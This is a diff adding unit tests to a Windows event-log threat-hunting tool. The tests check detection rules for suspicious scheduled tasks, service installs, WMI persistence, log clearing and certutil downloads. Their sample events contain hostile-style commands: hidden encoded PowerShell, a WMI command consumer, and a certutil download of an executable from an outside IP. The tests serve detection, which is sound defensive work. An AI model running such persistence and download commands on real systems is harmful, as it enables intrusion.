@@ -11,7 +11,7 @@ from pathlib import Path
 
 from evtxwriter import Ev, write_evtx
 
-from evtxhunter.evtx import build_event, read_events
+from evtxhunter.evtx import Event, build_event, read_events
 from evtxhunter.hunter import hunt
 from evtxhunter.rules import load_builtin
 
@@ -116,6 +116,67 @@ class Time(TempDir):
         path.write_bytes(bytes(b))
         _, stats = hunt([path], load_builtin())
         self.assertEqual(stats[0].time_mismatches, [])
+
+
+RULES = load_builtin()
+
+
+def hits(event_id, data, channel="Security", provider="Microsoft-Windows-Security-Auditing"):
+    e = Event(1, event_id, provider, channel, "WS01", T0, data=data)
+    return sorted(r.id for r in RULES if r.matches(e))
+
+
+class Persistence(unittest.TestCase):
+    TASK_BAD = "<Exec><Command>powershell.exe</Command><Arguments>-w hidden -enc AAAA</Arguments></Exec>"
+    TASK_OK = "<Exec><Command>C:\\Program Files\\Vendor\\upd.exe</Command></Exec>"
+    TASK_WINDOWS = ("<Exec><Command>%windir%\\system32\\rundll32.exe</Command><Arguments>"
+                    "%windir%\\system32\\shell32.dll,Control_RunDLL</Arguments></Exec>")
+
+    def test_scheduled_task_created_and_updated(self):
+        self.assertEqual(hits(4698, {"TaskName": "\\U", "TaskContent": self.TASK_BAD}), ["scheduled-task-suspicious"])
+        self.assertEqual(hits(4702, {"TaskName": "\\U", "TaskContentNew": self.TASK_BAD}),
+                         ["scheduled-task-updated-suspicious"])
+        self.assertEqual(hits(4702, {"TaskName": "\\U", "TaskContentNew": self.TASK_OK}), ["scheduled-task-updated"])
+        self.assertEqual(hits(4702, {"TaskName": "\\U", "TaskContentNew": self.TASK_WINDOWS}), ["scheduled-task-updated"])
+
+    def test_service_installs_in_both_logs(self):
+        self.assertEqual(hits(4697, {"ServiceName": "x", "ServiceFileName": "%COMSPEC% /c powershell -enc AAAA"}),
+                         ["service-suspicious-security"])
+        self.assertEqual(hits(4697, {"ServiceName": "x", "ServiceFileName": "C:\\Windows\\System32\\drivers\\x.sys"}),
+                         ["service-installed-security"])
+        self.assertEqual(hits(7045, {"ServiceName": "x", "ImagePath": "C:\\Users\\Public\\s.exe"}, channel="System",
+                              provider="Service Control Manager"), ["service-suspicious-imagepath"])
+
+    def test_wmi_permanent_consumers(self):
+        wmi = "Microsoft-Windows-WMI-Activity/Operational"
+        cmd = {"Namespace": "//./root/subscription", "ESS": "Evil",
+               "CONSUMER": 'CommandLineEventConsumer="Evil"',
+               "PossibleCause": 'Binding EventFilter: instance of __EventFilter { Query = "SELECT * FROM '
+                                '__InstanceModificationEvent"; }; Perm. Consumer: instance of CommandLineEventConsumer '
+                                '{ CommandLineTemplate = "powershell -enc AAAA"; };'}
+        log = {"Namespace": "//./root/subscription", "ESS": "SCM Event Log Filter",
+               "CONSUMER": 'NTEventLogEventConsumer="SCM Event Log Consumer"', "PossibleCause": "Binding EventFilter: ..."}
+        self.assertEqual(hits(5861, cmd, wmi, "Microsoft-Windows-WMI-Activity"), ["wmi-consumer-command"])
+        self.assertEqual(hits(5861, log, wmi, "Microsoft-Windows-WMI-Activity"), ["wmi-permanent-subscription"])
+        self.assertEqual(hits(5861, cmd, "Security"), [])          # the channel must match too
+
+    def test_process_creation_task_update_and_log_clearing_end_to_end(self):
+        with tempfile.TemporaryDirectory() as d:
+            path = Path(d, "Security.evtx")
+            write_evtx(path, [
+                Ev(1, T0, 4688, data={"CommandLine": "certutil.exe -urlcache -split -f http://203.0.113.50/t.exe t.exe",
+                                      "SubjectUserName": "a"}),
+                Ev(2, T0 + timedelta(seconds=5), 4702, data={"TaskName": "\\U", "TaskContentNew": self.TASK_BAD,
+                                                              "SubjectUserName": "a"}),
+                Ev(3, T0 + timedelta(seconds=9), 1102, provider="Microsoft-Windows-Eventlog",
+                   data={"SubjectUserName": "a", "SubjectDomainName": "WS01"})])
+            findings, _ = hunt([path], RULES)
+        by = {f.rule_id: f for f in findings}
+        for rid, record in (("lolbin-certutil-download", 1), ("scheduled-task-updated-suspicious", 2),
+                            ("security-log-cleared", 3)):
+            self.assertEqual(by[rid].record_ids, [record])
+            self.assertEqual(len(by[rid].record_offsets), 1)
+        self.assertEqual(by["scheduled-task-updated-suspicious"].mitre, ("T1053.005",))
 
 
 if __name__ == "__main__":
